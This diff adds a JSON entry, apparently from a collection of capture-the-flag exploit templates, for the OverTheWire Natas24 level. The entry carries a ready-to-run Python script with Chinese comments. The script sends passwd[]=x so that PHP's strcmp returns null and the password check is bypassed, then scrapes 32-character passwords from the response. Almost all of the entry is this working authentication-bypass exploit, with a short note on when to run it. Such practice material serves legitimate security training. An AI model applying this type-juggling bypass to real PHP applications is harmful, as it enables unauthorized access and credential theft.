@@ -1,0 +1,7 @@
+{
+  "id": "natas-strcmp-exec",
+  "title": "Natas24：passwd[]=x 绕过 strcmp 返回 null",
+  "purpose": "natas24 用 !strcmp($passwd,$secret) 校验；传数组 passwd[]=x 使 strcmp 返回 null，!null 为真。",
+  "code": "# NATAS_STRCMP_EXEC: strcmp(array,\"secret\") 返回 null，!null 为真；passwd[]=x 绕过\nimport base64\nimport re\nimport requests\n\nBASE = \"__BASE__\"\nUSER = \"__USER__\"\nPASSWORD = \"__PASSWORD__\"\n\nsession = requests.Session()\nsession.headers.update({\n    \"Authorization\": \"Basic \" + base64.b64encode(f\"{USER}:{PASSWORD}\".encode()).decode()\n})\n\n# 传 passwd 数组，PHP 的 strcmp(array, string) 返回 null，!null == true\nresp = session.get(BASE + \"?passwd[]=x\", timeout=10)\nprint(\"RESULT:\", re.findall(r\"[A-Za-z0-9]{32}\", resp.text), flush=True)\nprint(resp.text, flush=True)\n",
+  "note": "只对 natas24 模式、源码出现 strcmp/passwd 时执行一次。"
+}
